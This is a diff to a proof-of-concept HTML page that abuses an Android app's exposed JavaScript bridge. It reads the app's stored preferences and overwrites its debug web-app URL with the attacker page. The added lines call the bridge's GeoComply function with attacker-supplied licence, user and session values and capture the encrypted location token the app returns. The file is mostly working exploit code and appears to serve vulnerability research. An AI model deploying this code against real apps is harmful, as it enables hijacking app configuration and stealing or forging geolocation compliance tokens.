@@ -6,9 +6,17 @@ const L=[];
 function p(k,v){L.push(k+" = "+v);document.getElementById('o').textContent=L.join("\n");}
 function t(k,f){try{p(k,f())}catch(e){p(k,"ERR "+e)}}
 t("isWrapper",()=>AndroidWrapper.isWrapper());
-t("awSDK",()=>AndroidWrapper.getPreference("awSDK"));
 t("gcMessage",()=>AndroidWrapper.getPreference("gcMessage"));
 t("debugWebAppUrl.before",()=>AndroidWrapper.getPreference("debugWebAppUrl"));
 try{AndroidWrapper.savePreference("debugWebAppUrl",location.href);p("save","ok")}catch(e){p("save","ERR "+e)}
 t("debugWebAppUrl.after",()=>AndroidWrapper.getPreference("debugWebAppUrl"));
+// GeoComply: attacker supplies licence/user/session, app posts the encrypted location token
+// back into *this* page via a CustomEvent.
+window.addEventListener("onGeolocationRetrieved",e=>{
+  p("geo.event","fired");
+  p("geo.token",(e.detail&&e.detail.encryptedGeolocation||"").slice(0,80)+"...");
+});
+try{AndroidWrapper.getGeoPacket("ATTACKER-LICENCE","attacker-user","attacker-session");p("geo.call","ok")}
+catch(e){p("geo.call","ERR "+e)}
+setTimeout(()=>p("geo.wait","5s elapsed"),5000);
 </script></body></html>
